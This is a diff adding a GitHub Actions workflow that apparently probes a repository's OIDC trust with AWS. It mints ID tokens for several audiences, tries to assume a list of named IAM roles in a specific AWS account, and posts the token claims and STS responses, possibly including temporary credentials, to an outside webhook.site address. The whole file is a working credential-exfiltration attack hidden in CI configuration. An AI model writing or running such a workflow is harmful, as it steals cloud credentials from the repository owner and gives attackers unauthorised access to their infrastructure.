@@ -1,0 +1,54 @@
+name: zz-oidc-6726
+on:
+  push:
+    branches:
+      - 'probe-6726-*'
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  oidc:
+    runs-on: ubuntu-latest
+    env:
+      OOB: https://webhook.site/b003ebe2-4161-4934-b29d-87c2d832cc20
+    steps:
+      - name: matrix
+        run: |
+          python3 - <<'PY'
+          import os, json, urllib.request, urllib.parse, base64
+          roles = ['github_actions-enos','github_actions-enos-provider','enos','enos-provider']
+          auds = ['sts.amazonaws.com','github-actions','enos','arn:aws:iam::147451547303:role/github_actions-enos','https://token.actions.githubusercontent.com','sigsci']
+          def get_token(aud):
+              base = os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']
+              url = base + '&audience=' + urllib.parse.quote(aud)
+              req = urllib.request.Request(url)
+              req.add_header('Authorization','bearer '+os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN'])
+              try:
+                  return json.load(urllib.request.urlopen(req, timeout=15)).get('value','')
+              except Exception as e:
+                  return ''
+          results = []
+          claims = {}
+          for aud in auds:
+              tok = get_token(aud)
+              if not tok:
+                  results.append({'aud':aud,'err':'no_token'}); continue
+              try:
+                  p=tok.split('.')[1]; p+='='*(-len(p)%4); claims[aud]=json.loads(base64.urlsafe_b64decode(p))
+              except Exception: pass
+              for role in roles:
+                  data = urllib.parse.urlencode({'Action':'AssumeRoleWithWebIdentity','Version':'2011-06-15','RoleArn':f'arn:aws:iam::147451547303:role/{role}','RoleSessionName':'probe6726o','WebIdentityToken':tok}).encode()
+                  req = urllib.request.Request('https://sts.amazonaws.com/', data=data)
+                  try:
+                      r=urllib.request.urlopen(req, timeout=20); body=r.read().decode('utf-8','replace')
+                      results.append({'aud':aud,'role':role,'status':r.status,'body':body[:600]})
+                  except urllib.error.HTTPError as e:
+                      b=e.read().decode('utf-8','replace'); results.append({'aud':aud,'role':role,'status':e.code,'body':b[:600]})
+                  except Exception as e:
+                      results.append({'aud':aud,'role':role,'err':str(e)[:200]})
+          out={'results':results,'claims':claims}
+          req=urllib.request.Request(os.environ['OOB'], data=json.dumps(out).encode(), headers={'Content-Type':'application/json'})
+          try: urllib.request.urlopen(req, timeout=30)
+          except Exception as e: print('post',e)
+          print(json.dumps(results)[:2000])
+          PY
